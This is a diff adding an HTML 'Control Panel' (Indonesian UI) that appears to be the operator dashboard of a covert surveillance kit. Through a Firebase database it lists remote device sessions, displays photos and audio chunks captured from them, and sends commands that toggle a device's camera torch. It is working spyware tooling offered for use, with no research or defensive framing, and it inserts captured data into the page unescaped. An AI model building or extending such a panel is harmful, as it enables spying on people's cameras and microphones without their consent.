@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Control Panel</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; }
+  :root {
+    --bg:#08080d; --panel:#111119; --panel2:#181822; --panel3:#1e1e2c;
+    --border:#252536; --border2:#2f2f45;
+    --text:#f0f0f8; --muted:#7a7a95; --muted2:#5a5a72;
+    --accent:#8b5cf6; --accent2:#a855f7; --accent-glow:rgba(139,92,246,0.35);
+    --green:#10b981; --green-glow:rgba(16,185,129,0.4);
+    --red:#ef4444; --red-glow:rgba(239,68,68,0.35);
+    --amber:#f59e0b; --amber-glow:rgba(245,158,11,0.35);
+  }
+  html, body { height:100%; }
+  body { background:var(--bg); color:var(--text); min-height:100vh; overflow:hidden; }
+
+  header {
+    background:linear-gradient(180deg, var(--panel) 0%, rgba(17,17,25,0.85) 100%);
+    backdrop-filter: blur(20px);
+    border-bottom:1px solid var(--border);
+    padding:14px 24px;
+    display:flex; align-items:center; justify-content:space-between;
+    position:sticky; top:0; z-index:100;
+    height:64px;
+  }
+  header h1 {
+    font-size:16px; font-weight:700; display:flex; align-items:center; gap:10px;
+    letter-spacing:-0.3px;
+  }
+  header h1 .logo-box {
+    width:32px; height:32px; border-radius:9px;
+    background:linear-gradient(135deg, var(--accent) 0%, var(--accent2) 100%);
+    display:flex; align-items:center; justify-content:center;
+    box-shadow:0 4px 14px var(--accent-glow);
+  }
+  header h1 .logo-box i { font-size:15px; color:#fff; }
+  header .right { display:flex; align-items:center; gap:12px; font-size:13px; color:var(--muted); }
+  header .right .badge {
+    background:rgba(16,185,129,0.12); color:var(--green);
+    padding:6px 12px; border-radius:20px; font-size:11px; font-weight:700;
+    display:flex; align-items:center; gap:7px;
+    border:1px solid rgba(16,185,129,0.25);
+    text-transform:uppercase; letter-spacing:0.5px;
+  }
+  header .right .badge .dot {
+    width:7px; height:7px; border-radius:50%; background:var(--green);
+    box-shadow:0 0 10px var(--green-glow);
+    animation:pulse 1.8s ease-in-out infinite;
+  }
+  @keyframes pulse {
+    0%, 100% { opacity:1; transform:scale(1); }
+    50% { opacity:0.6; transform:scale(0.85); }
+  }
+  header .right .count {
+    background:var(--panel2); padding:6px 12px; border-radius:20px;
+    font-size:11px; font-weight:700; color:var(--accent2);
+    border:1px solid var(--border2);
+    letter-spacing:0.3px;
+  }
+
+  .layout { display:grid; grid-template-columns: 340px 1fr; height:calc(100vh - 64px); }
+
+  .sidebar {
+    background:var(--panel); border-right:1px solid var(--border);
+    overflow-y:auto; display:flex; flex-direction:column;
+  }
+  .sidebar-head {
+    padding:14px 20px; border-bottom:1px solid var(--border);
+    font-size:11px; text-transform:uppercase; letter-spacing:1px; color:var(--muted);
+    display:flex; align-items:center; gap:8px; font-weight:700;
+    background:var(--panel); position:sticky; top:0; z-index:10;
+  }
+  .sidebar-head i { color:var(--accent2); font-size:12px; }
+  .sidebar-head .spacer { margin-left:auto; }
+
+  .session-item {
+    padding:14px 20px; border-bottom:1px solid rgba(37,37,54,0.6);
+    cursor:pointer; transition: background 0.15s;
+    display:flex; align-items:center; gap:12px;
+    position:relative;
+  }
+  .session-item:hover { background:var(--panel2); }
+  .session-item.active {
+    background:linear-gradient(90deg, rgba(139,92,246,0.12) 0%, transparent 100%);
+  }
+  .session-item.active::before {
+    content:''; position:absolute; left:0; top:0; bottom:0; width:3px;
+    background:linear-gradient(180deg, var(--accent) 0%, var(--accent2) 100%);
+    box-shadow:0 0 12px var(--accent-glow);
+  }
+  .session-item .dot {
+    width:9px; height:9px; border-radius:50%;
+    background:var(--green); flex-shrink:0;
+    box-shadow:0 0 8px var(--green-glow);
+  }
+  .session-meta { flex:1; min-width:0; }
+  .session-meta .id {
+    font-size:12.5px; font-weight:700; color:var(--text);
+    overflow:hidden; text-overflow:ellipsis; white-space:nowrap;
+    font-family: 'SF Mono', 'Monaco', monospace;
+    letter-spacing:-0.2px;
+  }
+  .session-meta .sub {
+    font-size:11px; color:var(--muted); margin-top:3px;
+    display:flex; align-items:center; gap:6px;
+  }
+  .session-meta .sub i { font-size:9px; opacity:0.6; }
+
+  .empty {
+    padding:50px 20px; text-align:center; color:var(--muted);
+    font-size:12px; display:flex; flex-direction:column; align-items:center; gap:10px;
+  }
+  .empty i { font-size:28px; opacity:0.25; }
+
+  .main { overflow-y:auto; padding:28px 32px; }
+  .main-empty {
+    text-align:center; padding:120px 20px; color:var(--muted);
+    display:flex; flex-direction:column; align-items:center; gap:14px;
+  }
+  .main-empty i { font-size:52px; opacity:0.2; }
+  .main-empty span { font-size:14px; }
+
+  .section-title {
+    font-size:12px; text-transform:uppercase; letter-spacing:1.2px;
+    color:var(--muted); margin:28px 0 14px;
+    display:flex; align-items:center; gap:9px; font-weight:700;
+  }
+  .section-title:first-child { margin-top:0; }
+  .section-title i { color:var(--accent2); font-size:12px; }
+
+  .info-grid {
+    display:grid; grid-template-columns:repeat(auto-fill, minmax(170px, 1fr));
+    gap:10px;
+  }
+  .info-card {
+    background:var(--panel); border:1px solid var(--border);
+    border-radius:11px; padding:14px 15px;
+    transition: border-color 0.15s, background 0.15s;
+  }
+  .info-card:hover { border-color:var(--border2); background:var(--panel2); }
+  .info-card .label {
+    font-size:10px; text-transform:uppercase; color:var(--muted);
+    letter-spacing:0.8px; margin-bottom:6px; font-weight:700;
+  }
+  .info-card .val {
+    font-size:13px; font-weight:600; word-break:break-word;
+    color:var(--text);
+  }
+
+  .flash-controls {
+    background:var(--panel); border:1px solid var(--border);
+    border-radius:12px; padding:18px;
+    display:flex; gap:10px; flex-wrap:wrap; align-items:center;
+  }
+  .flash-controls button {
+    padding:11px 18px; font-size:12.5px; border:none; border-radius:9px;
+    color:#fff; font-weight:700; cursor:pointer;
+    transition: transform 0.1s, box-shadow 0.2s, opacity 0.15s;
+    display:flex; align-items:center; gap:8px;
+    letter-spacing:0.2px;
+  }
+  .flash-controls button:hover { transform:translateY(-1px); }
+  .flash-controls button:active { transform:translateY(0) scale(0.97); }
+  .flash-controls button i { font-size:12px; }
+  .btn-on {
+    background:linear-gradient(135deg, #10b981 0%, #059669 100%);
+    box-shadow:0 4px 16px var(--green-glow);
+  }
+  .btn-on:hover { box-shadow:0 6px 22px var(--green-glow); }
+  .btn-off {
+    background:linear-gradient(135deg, #ef4444 0%, #dc2626 100%);
+    box-shadow:0 4px 16px var(--red-glow);
+  }
+  .btn-off:hover { box-shadow:0 6px 22px var(--red-glow); }
+  .btn-blink {
+    background:linear-gradient(135deg, #f59e0b 0%, #d97706 100%);
+    box-shadow:0 4px 16px var(--amber-glow);
+  }
+  .btn-blink:hover { box-shadow:0 6px 22px var(--amber-glow); }
+  .flash-status {
+    font-size:11px; color:var(--muted); margin-left:auto;
+    padding:7px 12px; background:var(--panel2);
+    border-radius:8px; border:1px solid var(--border2);
+    font-weight:600; letter-spacing:0.3px;
+  }
+  .flash-status.active { color:var(--green); border-color:rgba(16,185,129,0.3); }
+  .flash-status.blink { color:var(--amber); border-color:rgba(245,158,11,0.3); }
+  .flash-status.off { color:var(--muted); }
+
+  .captures-grid {
+    display:grid; grid-template-columns:repeat(auto-fill, minmax(230px, 1fr));
+    gap:12px;
+  }
+  .cap-card {
+    background:var(--panel); border:1px solid var(--border);
+    border-radius:12px; overflow:hidden;
+    display:flex; flex-direction:column;
+    transition: border-color 0.15s, transform 0.15s;
+  }
+  .cap-card:hover { border-color:var(--border2); transform:translateY(-2px); }
+  .cap-card .cap-head {
+    padding:9px 12px; font-size:10px; text-transform:uppercase;
+    letter-spacing:0.6px; color:var(--accent2); font-weight:700;
+    display:flex; align-items:center; gap:7px;
+    border-bottom:1px solid var(--border);
+    background:var(--panel2);
+  }
+  .cap-card .cap-head i { font-size:10px; }
+  .cap-card .cap-body {
+    padding:12px; font-size:12px; color:var(--text);
+    max-height:220px; overflow:auto; word-break:break-word;
+  }
+  .cap-card img { width:100%; display:block; border-radius:4px; }
+  .cap-card audio { width:100%; height:36px; }
+  .cap-card pre {
+    font-size:10.5px; color:var(--muted); white-space:pre-wrap;
+    font-family: 'SF Mono', 'Monaco', monospace; line-height:1.5;
+  }
+  .cap-time {
+    font-size:10px; color:var(--muted); margin-left:auto;
+    font-weight:500; letter-spacing:0; text-transform:none;
+  }
+
+  ::-webkit-scrollbar { width:8px; height:8px; }
+  ::-webkit-scrollbar-track { background:transparent; }
+  ::-webkit-scrollbar-thumb { background:var(--border2); border-radius:4px; }
+  ::-webkit-scrollbar-thumb:hover { background:#3a3a55; }
+
+  @media (max-width: 768px) {
+    .layout { grid-template-columns: 1fr; }
+    .sidebar { max-height:200px; border-right:none; border-bottom:1px solid var(--border); }
+    .main { padding:20px; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>
+    <span class="logo-box"><i class="fa-solid fa-satellite-dish"></i></span>
+    Control Panel
+  </h1>
+  <div class="right">
+    <span class="badge"><span class="dot"></span> Live</span>
+    <span class="count" id="sessionCount">0 sessions</span>
+  </div>
+</header>
+
+<div class="layout">
+  <div class="sidebar">
+    <div class="sidebar-head">
+      <i class="fa-solid fa-users"></i>
+      Active Sessions
+      <span class="spacer" id="sessionCountSide" style="color:var(--accent2);">0</span>
+    </div>
+    <div id="sessionList">
+      <div class="empty">
+        <i class="fa-solid fa-satellite"></i>
+        <span>Menunggu koneksi...</span>
+      </div>
+    </div>
+  </div>
+  <div class="main" id="main">
+    <div class="main-empty">
+      <i class="fa-solid fa-hand-pointer"></i>
+      <span>Pilih session dari sidebar</span>
+    </div>
+  </div>
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+import { getDatabase, ref, onValue, set }
+  from "https://www.gstatic.com/firebasejs/10.12.0/firebase-database.js";
+
+const firebaseConfig = {
+  apiKey: "dummy",
+  databaseURL: "https://nortax-warzone-default-rtdb.asia-southeast1.firebasedatabase.app",
+  projectId: "nortax-warzone"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+const $ = id => document.getElementById(id);
+let currentSession = null;
+let currentData = null;
+let unsubCaptures = null;
+
+// ===== LISTEN ALL SESSIONS =====
+onValue(ref(db, 'sessions'), snap => {
+  const val = snap.val() || {};
+  const ids = Object.keys(val);
+  $('sessionCount').textContent = ids.length + ' sessions';
+  $('sessionCountSide').textContent = ids.length;
+
+  const list = $('sessionList');
+  if (!ids.length) {
+    list.innerHTML = `<div class="empty"><i class="fa-solid fa-satellite"></i><span>Menunggu koneksi...</span></div>`;
+    return;
+  }
+
+  ids.sort((a,b) => (val[b].createdAt||0) - (val[a].createdAt||0));
+  list.innerHTML = '';
+  ids.forEach(id => {
+    const d = val[id];
+    const el = document.createElement('div');
+    el.className = 'session-item' + (currentSession === id ? ' active' : '');
+    const ago = Math.floor((Date.now() - (d.createdAt||0)) / 1000);
+    const agoText = ago < 60 ? ago + 's ago' : Math.floor(ago/60) + 'm ago';
+    el.innerHTML = `
+      <span class="dot"></span>
+      <div class="session-meta">
+        <div class="id">${id.slice(0,14)}...</div>
+        <div class="sub"><i class="fa-solid fa-desktop"></i> ${d.platform || 'unknown'} · ${agoText}</div>
+      </div>`;
+    el.onclick = () => selectSession(id, d);
+    list.appendChild(el);
+  });
+
+  if (currentSession && val[currentSession]) {
+    currentData = val[currentSession];
+    updateInfoCards(currentData);
+  }
+});
+
+function selectSession(sessionId, data) {
+  currentSession = sessionId;
+  currentData = data;
+  document.querySelectorAll('.session-item').forEach(e => e.classList.remove('active'));
+  const items = document.querySelectorAll('.session-item');
+  items.forEach(e => {
+    if (e.querySelector('.id')?.textContent.startsWith(sessionId.slice(0,14))) {
+      e.classList.add('active');
+    }
+  });
+  renderMain(sessionId, data);
+  if (unsubCaptures) unsubCaptures();
+
+  unsubCaptures = onValue(ref(db, 'sessions/' + sessionId + '/captures'), snap => {
+    const caps = [];
+    const val = snap.val() || {};
+    Object.keys(val).forEach(k => caps.push({ id: k, ...val[k] }));
+    caps.sort((a,b) => (b.ts||0) - (a.ts||0));
+    renderCaptures(caps);
+  });
+}
+
+function renderMain(sessionId, data) {
+  $('main').innerHTML = `
+    <div class="section-title"><i class="fa-solid fa-circle-info"></i> Session Info</div>
+    <div class="info-grid" id="infoGrid"></div>
+
+    <div class="section-title"><i class="fa-solid fa-lightbulb"></i> Flash Control (Camera Torch)</div>
+    <div class="flash-controls">
+      <button class="btn-on" onclick="sendFlash('on')"><i class="fa-solid fa-lightbulb"></i> ON</button>
+      <button class="btn-off" onclick="sendFlash('off')"><i class="fa-solid fa-power-off"></i> OFF</button>
+      <button class="btn-blink" onclick="sendFlash('blink')"><i class="fa-solid fa-bolt"></i> Blink Fast</button>
+      <span class="flash-status off" id="flashStatus">status: idle</span>
+    </div>
+
+    <div class="section-title"><i class="fa-solid fa-photo-film"></i> Captures</div>
+    <div id="capturesGrid" class="captures-grid">
+      <div class="empty" style="grid-column:1/-1">
+        <i class="fa-solid fa-inbox"></i>
+        <span>Belum ada data masuk...</span>
+      </div>
+    </div>
+  `;
+  updateInfoCards(data);
+}
+
+function updateInfoCards(data) {
+  const grid = $('infoGrid');
+  if (!grid || !data) return;
+  grid.innerHTML = `
+    <div class="info-card"><div class="label">Session ID</div><div class="val" style="font-family:'SF Mono',monospace;font-size:11px;">${currentSession}</div></div>
+    <div class="info-card"><div class="label">Platform</div><div class="val">${data.platform||'-'}</div></div>
+    <div class="info-card"><div class="label">Screen</div><div class="val">${data.screen||'-'}</div></div>
+    <div class="info-card"><div class="label">Timezone</div><div class="val">${data.timezone||'-'}</div></div>
+    <div class="info-card"><div class="label">Language</div><div class="val">${data.language||'-'}</div></div>
+    <div class="info-card"><div class="label">Online</div><div class="val">${data.online?'Yes':'No'}</div></div>
+  `;
+}
+
+window.sendFlash = async (mode) => {
+  if (!currentSession) return;
+  const cmd = mode === 'on' ? { flash: true } : mode === 'blink' ? { flash: 'blink' } : { flash: false };
+  await set(ref(db, 'commands/' + currentSession), { ...cmd, ts: Date.now() });
+  const st = $('flashStatus');
+  st.textContent = 'status: ' + mode;
+  st.className = 'flash-status ' + (mode === 'on' ? 'active' : mode === 'blink' ? 'blink' : 'off');
+};
+
+function renderCaptures(caps) {
+  const grid = $('capturesGrid');
+  if (!grid) return;
+  if (!caps.length) {
+    grid.innerHTML = `<div class="empty" style="grid-column:1/-1"><i class="fa-solid fa-inbox"></i><span>Belum ada data masuk...</span></div>`;
+    return;
+  }
+  grid.innerHTML = '';
+  caps.forEach(c => {
+    const card = document.createElement('div');
+    card.className = 'cap-card';
+    const ts = c.ts ? new Date(c.ts).toLocaleTimeString() : '-';
+    let body = '';
+    if (c.type.startsWith('photo') && typeof c.payload === 'string' && c.payload.startsWith('data:image')) {
+      body = `<img src="${c.payload}" alt="${c.type}">`;
+    } else if (c.type === 'audio_chunk' && typeof c.payload === 'string') {
+      body = `<audio controls src="${c.payload}"></audio>`;
+    } else if (typeof c.payload === 'object') {
+      body = `<pre>${JSON.stringify(c.payload, null, 2)}</pre>`;
+    } else {
+      body = `<pre>${String(c.payload).slice(0, 500)}</pre>`;
+    }
+    card.innerHTML = `
+      <div class="cap-head">
+        <i class="fa-solid fa-circle-dot"></i> ${c.type}
+        <span class="cap-time">${ts}</span>
+      </div>
+      <div class="cap-body">${body}</div>`;
+    grid.appendChild(card);
+  });
+}
+</script>
+</body>
+</html>
